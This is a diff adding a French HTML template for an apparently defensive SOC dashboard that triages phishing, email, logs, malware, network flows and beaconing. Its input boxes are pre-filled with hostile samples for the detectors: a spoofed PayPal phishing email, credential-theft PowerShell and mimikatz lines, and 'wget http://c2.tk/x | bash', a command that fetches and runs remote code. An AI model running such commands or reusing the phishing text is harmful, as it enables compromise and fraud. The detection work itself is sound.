@@ -1,0 +1,206 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>{{ app_name }} v{{ version }}</title>
+<link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;700&family=IBM+Plex+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="/static/css/style.css">
+<script>
+  window.CORTEX_VERSION = {{ version|tojson }};
+  window.CORTEX_TOKEN = {{ token|tojson }};
+  window.SAHEL_URL = {{ sahel_url|tojson }};
+</script>
+</head>
+<body>
+<div class="shell">
+  <header class="topbar">
+    <div class="brand">
+      <span class="logo">◈</span>
+      <div>
+        <strong>HARMATTAN Cortex</strong>
+        <small>IA cyber v{{ version }} · historique · Sahel · explain</small>
+      </div>
+    </div>
+    <div class="model-pills" id="model-pills">
+      {% for name, info in models.items() %}
+      <span class="pill {{ 'ok' if info.ready else 'bad' }}">{{ name }} {{ '✓' if info.ready else '✗' }}</span>
+      {% endfor %}
+      <span class="pill {{ 'ok' if ollama else 'bad' }}">ollama {{ '✓' if ollama else '✗' }}</span>
+    </div>
+  </header>
+
+  <nav class="tabs">
+    <button class="tab active" data-tab="pipeline">Pipeline</button>
+    <button class="tab" data-tab="dashboard">Dashboard</button>
+    <button class="tab" data-tab="phishing">Phishing</button>
+    <button class="tab" data-tab="email">Email</button>
+    <button class="tab" data-tab="nids">NIDS</button>
+    <button class="tab" data-tab="logs">Logs</button>
+    <button class="tab" data-tab="malware">Malware</button>
+    <button class="tab" data-tab="beacon">Beaconing</button>
+    <button class="tab" data-tab="soc">SOC</button>
+    <button class="tab" data-tab="history">Historique</button>
+  </nav>
+
+  <main>
+    <section id="tab-dashboard" class="panel-view">
+      <h1>Cortex AI v{{ version }}</h1>
+      <p class="lead">Phishing · Email · NIDS/PCAP · Logs · Malware · Beaconing · Playbooks MITRE · bridge Sahel · explications RF · batch · retrain.</p>
+      <div class="cards">
+        <div class="card"><div class="k">Analyses</div><div class="v" id="dash-analyses">{{ stats.analyses or 0 }}</div></div>
+        <div class="card"><div class="k">Feedback</div><div class="v" id="dash-feedback">{{ stats.feedback or 0 }}</div></div>
+        <div class="card"><div class="k">Sahel</div><div class="v mono">{{ sahel_url }}</div></div>
+        <div class="card"><div class="k">Network</div><div class="v mono">{{ harmattan_url }}</div></div>
+      </div>
+      <div class="box">
+        <h2>Actions système</h2>
+        <div class="row">
+          <button id="btn-retrain">Réentraîner modèles</button>
+          <button class="secondary" id="btn-refresh-health">Health</button>
+          <button class="secondary" id="btn-push-test-sahel">Test push Sahel</button>
+        </div>
+        <pre id="health-json" class="result" style="margin-top:12px">…</pre>
+      </div>
+    </section>
+
+    <section id="tab-phishing" class="panel-view">
+      <h1>Phishing URL</h1>
+      <div class="box">
+        <label>URL</label>
+        <input type="text" id="phish-url" value="http://paypal-secure-login.tk/verify">
+        <label>Sujet</label>
+        <input type="text" id="phish-subject" value="URGENT: verify now!">
+        <label class="chk"><input type="checkbox" id="phish-push"> Push Sahel si suspect</label>
+        <div class="row">
+          <button id="btn-phish">Analyser</button>
+          <button class="secondary" id="btn-phish-batch-run">Batch (zone bas)</button>
+        </div>
+        <label>Batch URLs (1/ligne)</label>
+        <textarea id="phish-batch" rows="5" placeholder="https://...&#10;http://evil.tk/..."></textarea>
+      </div>
+      <div class="box result" id="phish-result">—</div>
+    </section>
+
+    <section id="tab-email" class="panel-view">
+      <h1>Email phishing</h1>
+      <div class="box">
+        <textarea id="email-raw" rows="12">From: PayPal Security &lt;paypaI-secure@gmail.com&gt;
+Reply-To: evil@mail.ru
+Subject: URGENT: verify your account now!
+
+Click http://paypal-secure-login.tk/verify immediately.
+</textarea>
+        <div class="row"><button id="btn-email">Analyser email</button></div>
+      </div>
+      <div class="box result" id="email-result">—</div>
+    </section>
+
+    <section id="tab-nids" class="panel-view">
+      <h1>NIDS · PCAP flows</h1>
+      <div class="row">
+        <button id="btn-nids-demo">Démos KDD</button>
+        <button class="secondary" id="btn-nids-custom-run">JSON record</button>
+      </div>
+      <textarea id="nids-json" rows="6">{
+  "protocol_type": "tcp", "service": "private", "flag": "S0",
+  "count": 400, "serror_rate": 1.0, "dst_host_serror_rate": 1.0
+}</textarea>
+      <h2 style="font-size:14px;margin-top:16px;">Packets → flows (JSON array)</h2>
+      <textarea id="pcap-packets" rows="5" placeholder='[{"src":"10.0.0.1","dst":"10.0.0.2","sport":1,"dport":22,"protocol":"TCP","length":60,"flags":"S"}]'></textarea>
+      <button id="btn-pcap-flows">Scorer flows</button>
+      <div class="box result" id="nids-result">—</div>
+    </section>
+
+    <section id="tab-logs" class="panel-view">
+      <h1>Anomalies logs</h1>
+      <div class="row">
+        <button class="secondary" id="btn-log-sample">Échantillon</button>
+        <button id="btn-log-analyze">Analyser</button>
+        <label class="chk"><input type="checkbox" id="log-push"> Push Sahel</label>
+      </div>
+      <textarea id="log-text" rows="12"></textarea>
+      <div class="box result" id="log-result">—</div>
+    </section>
+
+    <section id="tab-malware" class="panel-view">
+      <h1>Malware triage</h1>
+      <input type="text" id="mw-name" value="payload.ps1">
+      <textarea id="mw-content" rows="8">powershell -enc AAA
+Invoke-Expression $x
+mimikatz sekurlsa</textarea>
+      <div class="row">
+        <button id="btn-mw">Scorer</button>
+        <label class="file-btn secondary">Upload<input type="file" id="mw-file" hidden></label>
+      </div>
+      <div class="box result" id="mw-result">—</div>
+    </section>
+
+    <section id="tab-beacon" class="panel-view">
+      <h1>Beaconing / C2</h1>
+      <p class="muted">Détection d'intervalles réguliers (connexions périodiques).</p>
+      <div class="row">
+        <button id="btn-beacon-demo">Démo beacon 60s</button>
+        <button class="secondary" id="btn-beacon-json">Analyser JSON events</button>
+      </div>
+      <textarea id="beacon-json" rows="6" placeholder='[{"ts":1700000000,"src":"10.0.0.9","dst":"198.51.100.8","dport":443}]'></textarea>
+      <div class="box result" id="beacon-result">—</div>
+    </section>
+
+    <section id="tab-soc" class="panel-view">
+      <h1>Assistant SOC</h1>
+      <textarea id="soc-query" rows="4">Brute force SSH depuis 203.0.113.50, failed password root</textarea>
+      <label class="chk"><input type="checkbox" id="soc-llm"> LLM Ollama si dispo</label>
+      <button id="btn-soc">Playbook</button>
+      <div class="box result" id="soc-result">—</div>
+    </section>
+
+    <section id="tab-pipeline" class="panel-view active">
+      <h1>Pipeline multi-moteurs</h1>
+      <p class="lead">Point d'entrée unique · triage · case · 👍/👎 · push Sahel</p>
+      <label>URL</label>
+      <input id="pipe-url" value="http://office365-session-expired.xyz/login">
+      <label>Logs</label>
+      <textarea id="pipe-logs" rows="4">Mar 10 03:14:01 gw sshd: Failed password for root from 198.51.100.9
+Mar 10 03:14:02 gw sshd: Failed password for root from 198.51.100.9</textarea>
+      <label>Snippet malware</label>
+      <textarea id="pipe-content" rows="3">powershell -enc X; wget http://c2.tk/x | bash</textarea>
+      <label class="chk"><input type="checkbox" id="pipe-beacon" checked> Inclure démo beaconing</label>
+      <label class="chk"><input type="checkbox" id="pipe-push"> Push Sahel</label>
+      <label class="chk"><input type="checkbox" id="pipe-llm"> LLM</label>
+      <div class="row">
+        <button id="btn-pipe">⚡ Triage complet</button>
+        <button class="secondary" id="btn-export-case">Export case JSON</button>
+        <button class="secondary" id="btn-export-stix">Export STIX</button>
+        <button class="secondary" id="btn-export-pdf-case">Export PDF</button>
+      </div>
+      <div class="feedback-bar" id="pipe-feedback" hidden>
+        <span class="muted">Ce résultat est-il correct ?</span>
+        <button type="button" class="secondary" id="btn-thumb-up" title="Correct">👍 Utile</button>
+        <button type="button" class="secondary" id="btn-thumb-down" title="Faux positif / incorrect">👎 Incorrect</button>
+        <span class="muted" id="feedback-msg"></span>
+      </div>
+      <div class="box result" id="pipe-result">—</div>
+    </section>
+
+    <section id="tab-history" class="panel-view">
+      <h1>Historique & audit</h1>
+      <div class="row">
+        <button id="btn-hist-refresh">Rafraîchir</button>
+        <select id="hist-kind">
+          <option value="">Tous</option>
+          <option>phishing</option><option>email</option><option>logs</option>
+          <option>malware</option><option>nids</option><option>pipeline</option>
+          <option>beaconing</option><option>soc</option>
+        </select>
+      </div>
+      <div class="box result" id="hist-list">—</div>
+      <h2 style="font-size:14px;">Audit</h2>
+      <div class="box result" id="audit-list">—</div>
+    </section>
+  </main>
+  <footer>HARMATTAN Cortex v{{ version }} · NACF · port 8100 · modèles locaux</footer>
+</div>
+<script src="/static/js/app.js"></script>
+</body>
+</html>
